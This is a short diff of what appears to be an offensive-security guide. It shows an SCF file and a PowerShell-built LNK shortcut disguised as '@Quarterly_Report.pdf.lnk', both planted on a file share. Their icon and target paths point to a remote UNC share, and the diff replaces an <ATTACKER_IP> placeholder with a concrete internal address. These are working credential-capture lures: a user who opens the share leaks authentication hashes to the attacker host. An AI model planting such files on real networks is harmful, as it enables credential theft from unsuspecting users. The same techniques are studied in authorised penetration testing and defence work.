@@ -101,7 +101,7 @@ Create `@Update.scf` (the `@` ensures it sorts to the top):
 ```ini
 [Shell]
 Command=2
-IconFile=\\<ATTACKER_IP>\share\legit.ico
+IconFile=\\172.16.5.200\share\legit.ico
 [Taskbar]
 Command=ToggleDesktop
 ```
@@ -111,7 +111,7 @@ Create via PowerShell:
 ```powershell
 $objShell = New-Object -ComObject WScript.Shell
 $lnk = $objShell.CreateShortcut("\\<SHARE_PATH>\@Quarterly_Report.pdf.lnk")
-$lnk.TargetPath = "\\<ATTACKER_IP>\fake\share"
+$lnk.TargetPath = "\\172.16.5.200\fake\share"
 $lnk.IconLocation = "%windir%\system32\shell32.dll, 3"
 $lnk.WindowStyle = 1
 $lnk.Save()
